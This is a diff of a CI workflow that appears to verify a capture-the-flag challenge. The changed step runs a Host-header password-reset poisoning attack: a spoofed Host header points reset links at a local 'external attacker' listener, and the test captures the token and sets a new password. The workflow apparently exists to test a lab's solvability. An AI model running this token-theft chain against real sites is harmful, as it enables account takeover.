@@ -139,18 +139,23 @@ jobs:
             -o UserKnownHostsFile=/dev/null \
             diego@127.0.0.1 'sudo -n /opt/security/ml_security.py' > /tmp/forgot-root-review.log
           grep -Eq 'TTP_ROOT_CONTEXT[[:space:]]+0[[:space:]]+0[[:space:]]+0[[:space:]]+0' /tmp/forgot-root-review.log
-      - name: Verify Host-header reset visitor and token callback
+      - name: Verify Host-header reset visitor and external attacker callback
         run: |
           set -euo pipefail
-          docker exec -d forgot-ci sh -c 'nohup python3.8 -m http.server 18080 --bind 127.0.0.1 >/tmp/forgot-reset-callback.log 2>&1 &'
-          curl -fsS -H 'Host: 127.0.0.1:18080' \
+          host_gateway="$(docker network inspect bridge --format '{{(index .IPAM.Config 0).Gateway}}')"
+          test -n "$host_gateway"
+          nohup python3 -m http.server 18081 --bind 0.0.0.0 --directory /tmp >/tmp/forgot-reset-callback.log 2>&1 &
+          callback_pid=$!
+          trap 'kill "$callback_pid" 2>/dev/null || true' EXIT
+          curl -fsS -H "Host: ${host_gateway}:18081" \
             'http://127.0.0.1:18080/forgot?username=robert-dev-10090' >/tmp/forgot-reset-response
           grep -q 'Password reset link has been sent' /tmp/forgot-reset-response
           for attempt in $(seq 1 45); do
-            if docker exec forgot-ci grep -q 'GET /reset?token=' /tmp/forgot-reset-callback.log; then break; fi
+            if grep -q 'GET /reset?token=' /tmp/forgot-reset-callback.log; then break; fi
             sleep 1
           done
-          reset_path="$(docker exec forgot-ci sed -n 's/.*"GET \(\/reset?token=[^ ]*\) HTTP\/.*/\1/p' /tmp/forgot-reset-callback.log | tail -n 1)"
+          grep -q 'GET /reset?token=' /tmp/forgot-reset-callback.log
+          reset_path="$(sed -n 's/.*"GET \(\/reset?token=[^ ]*\) HTTP\/.*/\1/p' /tmp/forgot-reset-callback.log | tail -n 1)"
           test -n "$reset_path"
           curl -fsS -H 'Host: forgot.trytopwn.test' -X POST \
             --data-urlencode 'password=not-known-to-player' \
